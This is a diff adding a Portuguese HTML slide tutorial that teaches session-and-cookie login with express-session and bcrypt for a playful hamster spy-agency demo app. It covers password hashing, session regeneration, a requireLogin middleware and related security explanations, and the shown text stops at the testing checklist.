@@ -1,0 +1,848 @@
+<!DOCTYPE html>
+<html lang="pt-br">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Tutorial: Autenticação com Sessão</title>
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/highlight.js/11.9.0/styles/atom-one-light.min.css">
+<script src="https://cdnjs.cloudflare.com/ajax/libs/highlight.js/11.9.0/highlight.min.js"></script>
+<script src="https://cdnjs.cloudflare.com/ajax/libs/highlight.js/11.9.0/languages/javascript.min.js"></script>
+<script src="https://cdnjs.cloudflare.com/ajax/libs/highlight.js/11.9.0/languages/sql.min.js"></script>
+<script src="https://cdnjs.cloudflare.com/ajax/libs/highlight.js/11.9.0/languages/bash.min.js"></script>
+<script src="https://cdnjs.cloudflare.com/ajax/libs/highlight.js/11.9.0/languages/yaml.min.js"></script>
+<script src="https://cdnjs.cloudflare.com/ajax/libs/highlight.js/11.9.0/languages/xml.min.js"></script>
+<style>
+    :root {
+        --bg: #f7f5ef;
+        --bg-alt: #ffffff;
+        --card: #ffffff;
+        --accent: #a85f00;
+        --accent-2: #c0392b;
+        --text: #1f2333;
+        --text-dim: #5b6075;
+        --code-bg: #fafafa;
+        --border: #dde0ea;
+        --success: #1e7d3a;
+    }
+    * { box-sizing: border-box; }
+    html, body {
+        margin: 0; padding: 0; height: 100%;
+        background: radial-gradient(circle at 20% -10%, #fff1d1 0%, var(--bg) 55%);
+        color: var(--text);
+        font-family: "Segoe UI", system-ui, -apple-system, sans-serif;
+        overflow: hidden;
+    }
+    .progress-bar {
+        position: fixed; top: 0; left: 0; width: 100%; height: 5px;
+        background: var(--border); z-index: 50;
+    }
+    .progress-fill {
+        height: 100%; width: 4.7%;
+        background: linear-gradient(90deg, var(--accent), var(--accent-2));
+        transition: width .35s ease;
+    }
+    .menu-toggle {
+        position: fixed; top: 16px; left: 16px; z-index: 60;
+        background: var(--card); color: var(--text); border: 1px solid var(--border);
+        border-radius: 8px; padding: 8px 14px; cursor: pointer; font-size: .9rem;
+    }
+    .menu-toggle:hover { border-color: var(--accent); }
+    .step-menu {
+        position: fixed; top: 0; left: -320px; width: 300px; height: 100%;
+        background: var(--bg-alt); border-right: 1px solid var(--border);
+        z-index: 55; transition: left .3s ease; padding: 70px 0 20px;
+        overflow-y: auto;
+    }
+    .step-menu.open { left: 0; }
+    .step-menu h3 { padding: 0 20px; color: var(--text-dim); font-size: .8rem; text-transform: uppercase; letter-spacing: .08em; }
+    .step-menu ul { list-style: none; margin: 0; padding: 0; }
+    .step-menu li {
+        padding: 10px 20px; cursor: pointer; font-size: .88rem; color: var(--text-dim);
+        border-left: 3px solid transparent;
+    }
+    .step-menu li:hover { background: rgba(168,95,0,0.08); color: var(--text); }
+    .step-menu li.current { border-left-color: var(--accent); color: var(--accent); background: rgba(168,95,0,0.1); }
+    .deck { position: relative; width: 100%; height: 100vh; }
+    .slide {
+        position: absolute; inset: 0; display: none;
+        flex-direction: column; align-items: center; justify-content: center;
+        padding: 90px 8vw 110px;
+        opacity: 0; transform: translateY(12px);
+        transition: opacity .3s ease, transform .3s ease;
+    }
+    .slide.active { display: flex; opacity: 1; transform: translateY(0); }
+    .slide-inner { max-width: 920px; width: 100%; max-height: 100%; overflow-y: auto; padding-right: 6px; }
+    .step-chip {
+        display: inline-block; background: rgba(168,95,0,.12); color: var(--accent);
+        border: 1px solid rgba(168,95,0,.4); border-radius: 999px;
+        padding: 4px 14px; font-size: .78rem; font-weight: 600; letter-spacing: .05em;
+        text-transform: uppercase; margin-bottom: 14px;
+    }
+    .chip-danger { background: rgba(192,57,43,.12); color: var(--accent-2); border-color: rgba(192,57,43,.4); }
+    .chip-success { background: rgba(30,125,58,.12); color: var(--success); border-color: rgba(30,125,58,.4); }
+    h1 { font-size: 2.6rem; margin: 0 0 10px; }
+    h2 { font-size: 1.9rem; margin: 0 0 18px; line-height: 1.25; }
+    p, li { font-size: 1.05rem; line-height: 1.55; color: var(--text); }
+    .subtitle { color: var(--text-dim); font-size: 1.15rem; margin-bottom: 6px; }
+    .title-slide h1 { font-size: 3.2rem; }
+    .title-slide .emoji { font-size: 4rem; margin-bottom: 10px; }
+    .card-grid { display: grid; grid-template-columns: repeat(2, 1fr); gap: 14px; margin-top: 18px; }
+    .card {
+        background: var(--card); border: 1px solid var(--border); border-radius: 12px;
+        padding: 16px 18px;
+    }
+    .card strong { color: var(--accent); display: block; margin-bottom: 4px; }
+    pre {
+        background: var(--code-bg); border: 1px solid var(--border); border-radius: 10px;
+        padding: 14px 16px; overflow-x: auto; margin: 14px 0 6px; position: relative;
+        font-size: .86rem;
+    }
+    pre code { font-family: "Cascadia Code", Consolas, "Courier New", monospace; }
+    .code-block { position: relative; }
+    .code-label {
+        position: absolute; top: -11px; left: 14px; background: var(--accent); color: #ffffff;
+        font-size: .68rem; font-weight: 700; padding: 2px 9px; border-radius: 999px;
+        text-transform: uppercase; letter-spacing: .04em; z-index: 2;
+    }
+    .copy-btn {
+        position: absolute; top: 8px; right: 8px; background: var(--border); color: var(--text-dim);
+        border: none; border-radius: 6px; padding: 5px 10px; font-size: .72rem; cursor: pointer;
+        z-index: 2;
+    }
+    .copy-btn:hover { background: var(--accent); color: #ffffff; }
+    details {
+        background: rgba(168,95,0,.06); border: 1px solid rgba(168,95,0,.25);
+        border-radius: 10px; padding: 10px 16px; margin-top: 14px;
+    }
+    details summary { cursor: pointer; font-weight: 600; color: var(--accent); }
+    details p { margin: 10px 0 2px; color: var(--text-dim); font-size: .95rem; }
+    .diagram {
+        background: var(--code-bg); border: 1px solid var(--border); border-radius: 10px;
+        padding: 16px; font-family: Consolas, monospace; font-size: .85rem; white-space: pre;
+        color: var(--success); overflow-x: auto;
+    }
+    .checklist { list-style: none; padding: 0; margin-top: 16px; }
+    .checklist li { padding: 8px 0 8px 30px; position: relative; border-bottom: 1px dashed var(--border); }
+    .checklist li::before { content: "✓"; position: absolute; left: 0; color: var(--success); font-weight: 700; }
+    .controls {
+        position: fixed; bottom: 0; left: 0; width: 100%; z-index: 55;
+        display: flex; align-items: center; justify-content: center; gap: 16px;
+        padding: 16px; background: linear-gradient(0deg, var(--bg) 60%, transparent);
+    }
+    .controls button {
+        background: var(--card); color: var(--text); border: 1px solid var(--border);
+        border-radius: 8px; padding: 10px 18px; cursor: pointer; font-size: .92rem;
+    }
+    .controls button:hover:not(:disabled) { border-color: var(--accent); color: var(--accent); }
+    .controls button:disabled { opacity: .35; cursor: default; }
+    #counter { color: var(--text-dim); font-size: .9rem; min-width: 60px; text-align: center; }
+    .hint { color: var(--text-dim); font-size: .82rem; margin-top: 10px; }
+    kbd {
+        background: var(--border); border-radius: 4px; padding: 1px 6px; font-size: .8rem;
+        border-bottom: 2px solid #b8bccb;
+    }
+    a { color: var(--accent); }
+    ::-webkit-scrollbar { width: 8px; }
+    ::-webkit-scrollbar-thumb { background: var(--border); border-radius: 8px; }
+</style>
+</head>
+<body>
+
+<div class="progress-bar"><div class="progress-fill" id="progressFill"></div></div>
+<button class="menu-toggle" id="menuToggle">☰ Passos</button>
+
+<nav class="step-menu" id="stepMenu">
+    <h3>Índice do tutorial</h3>
+    <ul id="stepList"></ul>
+</nav>
+
+<div class="deck" id="deck">
+
+    <section class="slide active title-slide">
+        <div class="slide-inner" style="text-align:center;">
+            <div class="emoji">🐹🔐</div>
+            <h1>Crachá de Agente</h1>
+            <p class="subtitle">Autenticação de usuários com sessão e cookie na Agência de Hamsters Espiões</p>
+            <p class="hint">Use <kbd>←</kbd> <kbd>→</kbd> ou os botões abaixo para navegar · <kbd>☰ Passos</kbd> abre o índice</p>
+        </div>
+    </section>
+
+    <section class="slide">
+        <div class="slide-inner">
+            <span class="step-chip">Visão geral</span>
+            <h2>O que vamos construir</h2>
+            <p>Hoje qualquer pessoa que abre o site pode cadastrar agentes e apagar missões. Vamos criar um <strong>crachá</strong>: só agentes logados mexem nos dados; visitantes apenas olham.</p>
+            <div class="card-grid">
+                <div class="card"><strong>👤 Cadastro de usuário</strong>Tabela <code>usuarios</code> com senha guardada como hash (bcrypt)</div>
+                <div class="card"><strong>🔑 Login e logout</strong>Rotas <code>/login</code> e <code>/logout</code> que criam e destroem a sessão</div>
+                <div class="card"><strong>🛡️ Rotas protegidas</strong>Middleware <code>requireLogin</code> bloqueia POST, PUT e DELETE sem sessão</div>
+                <div class="card"><strong>👀 Views inteligentes</strong>Formulários aparecem apenas para quem está logado</div>
+            </div>
+            <p class="hint">Ponto de partida: o projeto do tutorial anterior (CRUD de agentes e missões com PostgreSQL funcionando).</p>
+        </div>
+    </section>
+
+    <section class="slide">
+        <div class="slide-inner">
+            <span class="step-chip">Conceito</span>
+            <h2>O problema: HTTP não tem memória</h2>
+            <p>O HTTP é <strong>stateless</strong>: cada requisição chega ao servidor como se fosse a primeira. Ele não sabe que a requisição de agora veio da mesma pessoa que fez login há 5 segundos.</p>
+            <div class="diagram">Navegador                                   Servidor
+   │  POST /login  (email + senha)              │
+   │ ─────────────────────────────────────────▶ │  "Senha certa! Bem-vindo."
+   │                                            │
+   │  POST /agentes  (nome=Pipoca)              │
+   │ ─────────────────────────────────────────▶ │  "Quem é você mesmo? 🤔"</div>
+            <p>Precisamos de algo que o navegador mande <strong>em toda requisição</strong> para provar quem é. Esse algo é o <strong>cookie</strong>.</p>
+            <details>
+                <summary>💡 Analogia da agência</summary>
+                <p>Na portaria você mostra seus documentos <em>uma vez</em> (login) e recebe um crachá com um número (cookie). Nas outras salas você só mostra o crachá. A lista de quem é dono de cada número fica com a portaria (sessão no servidor) — o crachá em si não tem seus dados.</p>
+            </details>
+        </div>
+    </section>
+
+    <section class="slide">
+        <div class="slide-inner">
+            <span class="step-chip">Conceito</span>
+            <h2>Sessão + cookie: como funciona</h2>
+            <div class="diagram">Navegador                                   Servidor (express-session)
+   │  POST /login  (email + senha)              │
+   │ ─────────────────────────────────────────▶ │  confere senha no banco
+   │                                            │  cria sessão  s:4f9a… = { usuarioId: 1 }
+   │  ◀───────────────────────────────────────  │
+   │  Set-Cookie: connect.sid=s:4f9a…           │
+   │                                            │
+   │  POST /agentes                             │
+   │  Cookie: connect.sid=s:4f9a…               │
+   │ ─────────────────────────────────────────▶ │  procura s:4f9a… no armazenamento
+   │                                            │  achou usuarioId 1 → pode cadastrar ✓</div>
+            <div class="card-grid">
+                <div class="card"><strong>🍪 Cookie (no navegador)</strong>Guarda <em>só o ID</em> da sessão, assinado com um segredo para não ser falsificado.</div>
+                <div class="card"><strong>🗄️ Sessão (no servidor)</strong>Guarda os dados de verdade: <code>usuarioId</code>, <code>usuarioEmail</code>… O navegador nunca vê isso.</div>
+            </div>
+        </div>
+    </section>
+
+    <section class="slide">
+        <div class="slide-inner">
+            <span class="step-chip">Passo 1</span>
+            <h2>Instalar as dependências</h2>
+            <p>Duas bibliotecas novas:</p>
+            <ul>
+                <li><code>express-session</code> — cria e lê a sessão, e envia o cookie automaticamente.</li>
+                <li><code>bcrypt</code> — transforma a senha em um <em>hash</em> que não pode ser revertido.</li>
+            </ul>
+            <div class="code-block">
+                <span class="code-label">terminal</span>
+                <pre><code class="language-bash">npm install express-session bcrypt</code></pre>
+                <button class="copy-btn">Copiar</button>
+            </div>
+            <p>Depois, no <code>.env</code>, adicione um segredo para assinar os cookies (invente uma frase longa):</p>
+            <div class="code-block">
+                <span class="code-label">.env</span>
+                <pre><code class="language-bash">SESSION_SECRET=hamsters-nunca-revelam-onde-esconderam-as-sementes</code></pre>
+                <button class="copy-btn">Copiar</button>
+            </div>
+            <details>
+                <summary>💡 Por que o segredo vai no .env?</summary>
+                <p>Quem conhece o segredo consegue forjar cookies válidos. Ele não pode ir para o GitHub — e o <code>.env</code> já está no <code>.gitignore</code>.</p>
+            </details>
+        </div>
+    </section>
+
+    <section class="slide">
+        <div class="slide-inner">
+            <span class="step-chip">Passo 2</span>
+            <h2>Tabela de usuários</h2>
+            <p>Adicione ao final de <code>src/data/schema.sql</code>. Note que a coluna é <code>senha_hash</code>: <strong>nunca</strong> guardamos a senha em texto.</p>
+            <div class="code-block">
+                <span class="code-label">src/data/schema.sql</span>
+                <pre><code class="language-sql">DROP TABLE IF EXISTS usuarios;
+CREATE TABLE usuarios (
+    id SERIAL PRIMARY KEY,
+    nome VARCHAR(100),
+    email VARCHAR(150) UNIQUE NOT NULL,
+    senha_hash VARCHAR(60) NOT NULL,
+    ultimo_login TIMESTAMP WITH TIME ZONE,
+    data_criacao TIMESTAMP WITH TIME ZONE DEFAULT CURRENT_TIMESTAMP
+);
+
+-- senha de teste: 123456
+INSERT INTO usuarios (nome, email, senha_hash) VALUES
+    ('Comandante Biscoito', 'comandante@agencia.com',
+     '$2a$12$kHmEJdnoWcfzkKO8TBC2Euw1dX8iWzFznZ82NPXfWnP42hnIKf.3S');</code></pre>
+                <button class="copy-btn">Copiar</button>
+            </div>
+            <details>
+                <summary>⚠️ O banco não mudou! Por quê?</summary>
+                <p>O Postgres só executa o <code>schema.sql</code> quando o volume está <em>vazio</em>. Recrie o volume (isso apaga os dados de teste):</p>
+                <pre><code class="language-bash">docker compose down -v
+docker compose up -d</code></pre>
+            </details>
+        </div>
+    </section>
+
+    <section class="slide">
+        <div class="slide-inner">
+            <span class="step-chip">Conceito</span>
+            <h2>Hash de senha com bcrypt</h2>
+            <p>Um <strong>hash</strong> é uma função de mão única: de <code>123456</code> sai <code>$2a$12$kHmE…</code>, mas do hash não dá para voltar à senha. Se o banco vazar, as senhas continuam protegidas.</p>
+            <div class="diagram">bcrypt.hash("123456", 12) ──▶
+
+$2a$12$kHmEJdnoWcfzkKO8TBC2Euw1dX8iWzFznZ82NPXfWnP42hnIKf.3S
+ │  │  │                     │
+ │  │  │                     └─ hash da senha (31 caracteres)
+ │  │  └─ salt aleatório (22 caracteres)
+ │  └─ custo: 2¹² = 4096 rodadas
+ └─ versão do algoritmo</div>
+            <p>Teste no terminal — rode duas vezes e compare:</p>
+            <div class="code-block">
+                <span class="code-label">terminal</span>
+                <pre><code class="language-bash">node -e "require('bcrypt').hash('123456', 10).then(console.log)"</code></pre>
+                <button class="copy-btn">Copiar</button>
+            </div>
+            <details>
+                <summary>💡 Saíram hashes diferentes. Como o login funciona então?</summary>
+                <p>Cada hash tem um <em>salt</em> aleatório embutido. O <code>bcrypt.compare(senha, hash)</code> lê o salt de dentro do hash, refaz a conta e compara. Por isso não fazemos <code>WHERE senha_hash = ...</code> no SQL.</p>
+            </details>
+        </div>
+    </section>
+
+    <section class="slide">
+        <div class="slide-inner">
+            <span class="step-chip">Passo 3</span>
+            <h2>Configurar o express-session</h2>
+            <p>Em <code>src/index.js</code>, logo <strong>depois</strong> do <code>app.set("view engine", "ejs")</code> e <strong>antes</strong> de todas as rotas:</p>
+            <div class="code-block">
+                <span class="code-label">src/index.js</span>
+                <pre><code class="language-javascript">const session = require("express-session");
+
+app.use(session({
+    secret: process.env.SESSION_SECRET,  // assina o cookie (anti-falsificação)
+    resave: false,                       // não regrava a sessão se nada mudou
+    saveUninitialized: false,            // não cria sessão para quem não usou
+    cookie: {
+        httpOnly: true,   // JavaScript da página NÃO consegue ler o cookie
+        secure: false,    // true em produção (só envia via HTTPS)
+        sameSite: "lax",  // não envia o cookie em POSTs vindos de outros sites
+        maxAge: 1000 * 60 * 60  // expira em 1 hora
+    }
+}));</code></pre>
+                <button class="copy-btn">Copiar</button>
+            </div>
+            <details>
+                <summary>💡 E se eu colocar depois das rotas?</summary>
+                <p>Middlewares rodam na ordem em que são registrados. Rotas declaradas antes do <code>session()</code> recebem <code>req.session</code> como <code>undefined</code>.</p>
+            </details>
+            <details>
+                <summary>⚠️ Erro "secret option required for sessions"?</summary>
+                <p>O <code>SESSION_SECRET</code> não foi lido. Confira se ele está no <code>.env</code> e se o <code>require("./data/db")</code> (que carrega o dotenv) vem antes deste bloco.</p>
+            </details>
+        </div>
+    </section>
+
+    <section class="slide">
+        <div class="slide-inner">
+            <span class="step-chip">Experimento</span>
+            <h2>Vendo a sessão funcionar</h2>
+            <p>Antes do login, vamos <em>ver</em> a sessão. Adicione uma rota temporária:</p>
+            <div class="code-block">
+                <span class="code-label">src/index.js (temporário)</span>
+                <pre><code class="language-javascript">app.get("/contador", (req, res) =&gt; {
+    req.session.visitas = (req.session.visitas || 0) + 1;
+    res.send(`Visitas: ${req.session.visitas} · ID da sessão: ${req.sessionID}`);
+});</code></pre>
+                <button class="copy-btn">Copiar</button>
+            </div>
+            <ol>
+                <li>Abra <a href="http://localhost:3000/contador">/contador</a> e dê F5 várias vezes.</li>
+                <li><kbd>F12</kbd> → <strong>Application</strong> → <strong>Cookies</strong>: encontre o <code>connect.sid</code>.</li>
+                <li>Abra a mesma URL numa <strong>janela anônima</strong>. O contador recomeça. Por quê?</li>
+                <li>Apague o cookie no DevTools e recarregue. O que aconteceu?</li>
+                <li>Salve o <code>index.js</code> (o <code>node --watch</code> reinicia). E agora?</li>
+            </ol>
+            <details>
+                <summary>💡 Resposta do item 5</summary>
+                <p>Por padrão o express-session guarda as sessões na <strong>memória</strong> do processo Node (<code>MemoryStore</code>). Reiniciou, perdeu tudo — inclusive os logins! Durante o tutorial, sempre que salvar um arquivo você vai precisar logar de novo. Em produção usa-se um store persistente (ex.: <code>connect-pg-simple</code>). Depois do teste, apague a rota <code>/contador</code>.</p>
+            </details>
+        </div>
+    </section>
+
+    <section class="slide">
+        <div class="slide-inner">
+            <span class="step-chip">Passo 4</span>
+            <h2>Tela de login e cadastro</h2>
+            <p>Crie <code>src/views/login.ejs</code> com dois formulários: entrar e criar conta.</p>
+            <div class="code-block">
+                <span class="code-label">src/views/login.ejs</span>
+                <pre><code class="language-html">&lt;!DOCTYPE html&gt;
+&lt;html lang="pt-br"&gt;
+&lt;head&gt;
+    &lt;meta charset="UTF-8"&gt;
+    &lt;title&gt;Login — Agência de Hamsters Espiões&lt;/title&gt;
+    &lt;link rel="stylesheet" href="/css/style.css"&gt;
+&lt;/head&gt;
+&lt;body&gt;
+    &lt;h1&gt;🐹 Login&lt;/h1&gt;
+
+    &lt;% if (erro) { %&gt;
+        &lt;p style="color: red;"&gt;&lt;%= erro %&gt;&lt;/p&gt;
+    &lt;% } %&gt;
+
+    &lt;form action="/login" method="POST"&gt;
+        &lt;label for="email"&gt;E-mail:&lt;/label&gt;
+        &lt;input type="email" id="email" name="email" required&gt;
+        &lt;label for="senha"&gt;Senha:&lt;/label&gt;
+        &lt;input type="password" id="senha" name="senha" required&gt;
+        &lt;button type="submit"&gt;Entrar&lt;/button&gt;
+    &lt;/form&gt;
+
+    &lt;hr&gt;
+    &lt;h2&gt;Criar conta&lt;/h2&gt;
+    &lt;form action="/usuarios" method="POST"&gt;
+        &lt;label for="novoEmail"&gt;E-mail:&lt;/label&gt;
+        &lt;input type="email" id="novoEmail" name="email" required&gt;
+        &lt;label for="novaSenha"&gt;Senha (mín. 6 caracteres):&lt;/label&gt;
+        &lt;input type="password" id="novaSenha" name="senha" minlength="6" required&gt;
+        &lt;button type="submit"&gt;Cadastrar&lt;/button&gt;
+    &lt;/form&gt;
+
+    &lt;br&gt;&lt;a href="/"&gt;Voltar ao início&lt;/a&gt;
+&lt;/body&gt;
+&lt;/html&gt;</code></pre>
+                <button class="copy-btn">Copiar</button>
+            </div>
+            <p>E a rota que mostra a tela:</p>
+            <div class="code-block">
+                <span class="code-label">src/index.js</span>
+                <pre><code class="language-javascript">app.get("/login", (req, res) =&gt; {
+    res.render("login", { erro: null });
+});</code></pre>
+                <button class="copy-btn">Copiar</button>
+            </div>
+        </div>
+    </section>
+
+    <section class="slide">
+        <div class="slide-inner">
+            <span class="step-chip">Passo 5</span>
+            <h2>Cadastrar usuário</h2>
+            <p>No topo do <code>index.js</code>, importe o bcrypt. Depois crie a rota que recebe o formulário de cadastro:</p>
+            <div class="code-block">
+                <span class="code-label">src/index.js</span>
+                <pre><code class="language-javascript">const bcrypt = require("bcrypt");
+
+app.post("/usuarios", async (req, res) =&gt; {
+    const { email, senha } = req.body;
+
+    if (!email || !senha || senha.length &lt; 6) {
+        return res.status(400).render("login", {
+            erro: "Informe e-mail e uma senha com pelo menos 6 caracteres."
+        });
+    }
+
+    try {
+        // 10 = custo: quanto maior, mais lento (e mais difícil de quebrar)
+        const senhaHash = await bcrypt.hash(senha, 10);
+
+        await pool.query(
+            "INSERT INTO usuarios (email, senha_hash) VALUES ($1, $2)",
+            [email.trim().toLowerCase(), senhaHash]
+        );
+        res.redirect("/login");
+    } catch (err) {
+        if (err.code === "23505") { // violação de UNIQUE no Postgres
+            return res.status(409).render("login", { erro: "Este e-mail já está cadastrado." });
+        }
+        console.error(err);
+        res.status(500).send("Erro ao cadastrar usuário.");
+    }
+});</code></pre>
+                <button class="copy-btn">Copiar</button>
+            </div>
+            <p><strong>Teste:</strong> cadastre um usuário e confira no banco que a senha está irreconhecível:</p>
+            <div class="code-block">
+                <span class="code-label">terminal</span>
+                <pre><code class="language-bash">docker exec -it agencia_hamsters_db psql -U postgres -d agencia_hamsters -c "SELECT email, senha_hash FROM usuarios;"</code></pre>
+                <button class="copy-btn">Copiar</button>
+            </div>
+        </div>
+    </section>
+
+    <section class="slide">
+        <div class="slide-inner">
+            <span class="step-chip">Passo 6</span>
+            <h2>Conferir e-mail e senha</h2>
+            <p>Uma função que devolve o usuário se as credenciais estiverem certas, ou <code>null</code> se não:</p>
+            <div class="code-block">
+                <span class="code-label">src/index.js</span>
+                <pre><code class="language-javascript">async function autenticar(email, senha) {
+    const result = await pool.query(
+        "SELECT * FROM usuarios WHERE email = $1",
+        [email.trim().toLowerCase()]
+    );
+    const usuario = result.rows[0];
+    if (!usuario) return null;
+
+    const senhaValida = await bcrypt.compare(senha, usuario.senha_hash);
+    return senhaValida ? usuario : null;
+}</code></pre>
+                <button class="copy-btn">Copiar</button>
+            </div>
+            <details>
+                <summary>💡 Por que a mensagem de erro será genérica?</summary>
+                <p>Se respondêssemos "e-mail não existe" e "senha errada" separadamente, um atacante descobriria quais e-mails têm conta. Por isso a tela dirá apenas <em>"E-mail ou senha inválidos"</em>.</p>
+            </details>
+        </div>
+    </section>
+
+    <section class="slide">
+        <div class="slide-inner">
+            <span class="step-chip">Passo 7</span>
+            <h2>Login: criar a sessão</h2>
+            <p>O momento central do tutorial: com a senha certa, gravamos quem é o usuário em <code>req.session</code>.</p>
+            <div class="code-block">
+                <span class="code-label">src/index.js</span>
+                <pre><code class="language-javascript">app.post("/login", async (req, res) =&gt; {
+    const { email, senha } = req.body;
+
+    try {
+        const usuario = await autenticar(email || "", senha || "");
+        if (!usuario) {
+            return res.status(401).render("login", { erro: "E-mail ou senha inválidos." });
+        }
+
+        // Gera um ID de sessão NOVO no login (evita "session fixation")
+        req.session.regenerate((err) =&gt; {
+            if (err) {
+                console.error(err);
+                return res.status(500).send("Erro ao criar sessão.");
+            }
+            req.session.usuarioId = usuario.id;
+            req.session.usuarioEmail = usuario.email;
+            res.redirect("/agentes");
+        });
+    } catch (err) {
+        console.error(err);
+        res.status(500).send("Erro ao autenticar.");
+    }
+});</code></pre>
+                <button class="copy-btn">Copiar</button>
+            </div>
+            <details>
+                <summary>💡 O que é session fixation?</summary>
+                <p>Um atacante poderia plantar um ID de sessão conhecido no navegador da vítima antes do login. Se o ID não mudasse, depois que a vítima logasse o atacante usaria o mesmo ID. O <code>regenerate()</code> descarta o ID antigo e cria outro.</p>
+            </details>
+            <p class="hint">Teste: faça login com <code>comandante@agencia.com</code> / <code>123456</code> e veja no DevTools que o valor do <code>connect.sid</code> mudou.</p>
+        </div>
+    </section>
+
+    <section class="slide">
+        <div class="slide-inner">
+            <span class="step-chip">Passo 8</span>
+            <h2>Quem está logado? (em todas as views)</h2>
+            <p>Tudo que colocamos em <code>res.locals</code> fica disponível em qualquer <code>.ejs</code>. Adicione logo após o <code>app.use(session(...))</code>:</p>
+            <div class="code-block">
+                <span class="code-label">src/index.js</span>
+                <pre><code class="language-javascript">app.use((req, res, next) =&gt; {
+    res.locals.usuarioEmail = req.session.usuarioEmail || null;
+    next();
+});</code></pre>
+                <button class="copy-btn">Copiar</button>
+            </div>
+            <p>Crie um <em>partial</em> (pedaço de view reaproveitável) com a barra do usuário:</p>
+            <div class="code-block">
+                <span class="code-label">src/views/partials/usuario.ejs</span>
+                <pre><code class="language-html">&lt;% if (usuarioEmail) { %&gt;
+    &lt;p&gt;
+        Logado como &lt;strong&gt;&lt;%= usuarioEmail %&gt;&lt;/strong&gt; —
+        &lt;form action="/logout" method="POST" style="display:inline;"&gt;
+            &lt;button type="submit"&gt;Sair&lt;/button&gt;
+        &lt;/form&gt;
+    &lt;/p&gt;
+&lt;% } else { %&gt;
+    &lt;p&gt;&lt;a href="/login"&gt;Entrar&lt;/a&gt; para cadastrar agentes e missões&lt;/p&gt;
+&lt;% } %&gt;</code></pre>
+                <button class="copy-btn">Copiar</button>
+            </div>
+            <p>Inclua no começo do <code>&lt;body&gt;</code> de <code>index.ejs</code>, <code>agentes.ejs</code> e <code>agente.ejs</code>:</p>
+            <div class="code-block">
+                <span class="code-label">views/*.ejs</span>
+                <pre><code class="language-html">&lt;%- include("partials/usuario") %&gt;</code></pre>
+                <button class="copy-btn">Copiar</button>
+            </div>
+            <details>
+                <summary>💡 Por que &lt;%- e não &lt;%= ?</summary>
+                <p><code>&lt;%=</code> escapa o HTML (mostra as tags como texto). <code>&lt;%-</code> insere o HTML cru — necessário para o include, mas <strong>perigoso</strong> com dados digitados por usuários (abre espaço para XSS).</p>
+            </details>
+        </div>
+    </section>
+
+    <section class="slide">
+        <div class="slide-inner">
+            <span class="step-chip">Passo 9</span>
+            <h2>Logout: destruir a sessão</h2>
+            <div class="code-block">
+                <span class="code-label">src/index.js</span>
+                <pre><code class="language-javascript">app.post("/logout", (req, res) =&gt; {
+    req.session.destroy((err) =&gt; {
+        if (err) console.error(err);
+        res.clearCookie("connect.sid"); // remove o crachá do navegador
+        res.redirect("/");
+    });
+});</code></pre>
+                <button class="copy-btn">Copiar</button>
+            </div>
+            <details>
+                <summary>💡 Por que logout é POST e não um link GET?</summary>
+                <p>GET deve ser "seguro" (não alterar nada). Com GET, uma simples <code>&lt;img src="/logout"&gt;</code> em outro site deslogaria o usuário. Com POST + <code>sameSite: "lax"</code>, o navegador não envia o cookie em formulários vindos de outro domínio.</p>
+            </details>
+            <p class="hint">Teste: clique em <em>Sair</em> e confira no DevTools que o <code>connect.sid</code> sumiu.</p>
+        </div>
+    </section>
+
+    <section class="slide">
+        <div class="slide-inner">
+            <span class="step-chip">Passo 10</span>
+            <h2>O porteiro: middleware requireLogin</h2>
+            <p>Um middleware é uma função que roda <em>antes</em> da rota. Se não houver sessão, ele barra; se houver, chama <code>next()</code> e a rota segue.</p>
+            <div class="code-block">
+                <span class="code-label">src/index.js</span>
+                <pre><code class="language-javascript">function requireLogin(req, res, next) {
+    if (!req.session.usuarioId) {
+        return res.status(401).send("É preciso fazer login para realizar esta ação.");
+    }
+    next();
+}</code></pre>
+                <button class="copy-btn">Copiar</button>
+            </div>
+            <p>Coloque-o entre o caminho e o handler de cada rota que <strong>altera</strong> dados:</p>
+            <div class="code-block">
+                <span class="code-label">src/index.js</span>
+                <pre><code class="language-javascript">app.post("/agentes", requireLogin, async (req, res) =&gt; { /* ... */ });
+app.post("/agentes/:id/missoes", requireLogin, async (req, res) =&gt; { /* ... */ });
+app.put("/missoes/:id", requireLogin, async (req, res) =&gt; { /* ... */ });
+app.delete("/missoes/:id", requireLogin, async (req, res) =&gt; { /* ... */ });</code></pre>
+                <button class="copy-btn">Copiar</button>
+            </div>
+            <div class="diagram">requisição ──▶ session() ──▶ requireLogin ──▶ handler da rota
+                                   │
+                                   └─ sem usuarioId? ──▶ 401 (para aqui)</div>
+            <p class="hint">As rotas GET continuam públicas: visitantes podem ver os agentes.</p>
+        </div>
+    </section>
+
+    <section class="slide">
+        <div class="slide-inner">
+            <span class="step-chip">Passo 11</span>
+            <h2>Esconder os formulários</h2>
+            <p>Para o visitante não ver botões que não pode usar, envolva os formulários com um <code>if</code>. Em <code>agentes.ejs</code>:</p>
+            <div class="code-block">
+                <span class="code-label">src/views/agentes.ejs</span>
+                <pre><code class="language-html">&lt;% if (usuarioEmail) { %&gt;
+    &lt;h2&gt;Cadastrar Novo Agente&lt;/h2&gt;
+    &lt;form action="/agentes" method="POST"&gt;
+        ... (formulário que já existia) ...
+    &lt;/form&gt;
+&lt;% } %&gt;</code></pre>
+                <button class="copy-btn">Copiar</button>
+            </div>
+            <p>Faça o mesmo em <code>agente.ejs</code> com os três formulários: o <strong>checkbox</strong> (PUT), o botão <strong>Excluir</strong> (DELETE) e <strong>Cadastrar Nova Missão</strong>.</p>
+            <details>
+                <summary>🚨 Esconder o botão já não basta?</summary>
+                <p><strong>Não!</strong> Esconder é só usabilidade. Qualquer um pode mandar um POST direto com <code>curl</code> ou pelo DevTools. Quem protege de verdade é o <code>requireLogin</code> no servidor. Regra de ouro: <em>nunca confie no front-end</em>.</p>
+            </details>
+        </div>
+    </section>
+
+    <section class="slide">
+        <div class="slide-inner">
+            <span class="step-chip">Testar</span>
+            <h2>Testando tudo</h2>
+            <ul class="checklist">
+                <li>Deslogado: <code>/agentes</code> aparece, mas sem formulário de cadastro</li>
+                <li>Login com senha errada mostra "E-mail ou senha inválidos"</li>
+                <li>Login com <code>comandante@agencia.com</code> / <code>123456</code> leva para <code>/agentes</code> e mostra o e-mail</li>
+                <li>Logado: consigo cadastrar agente, missão, marcar e excluir missão</li>
+                <li>Cadastrar o mesmo e-mail duas vezes mostra "já está cadastrado"</li>
+                <li>Depois de <em>Sair</em>, os formulários somem e o cookie é removido</li>
+            </ul>
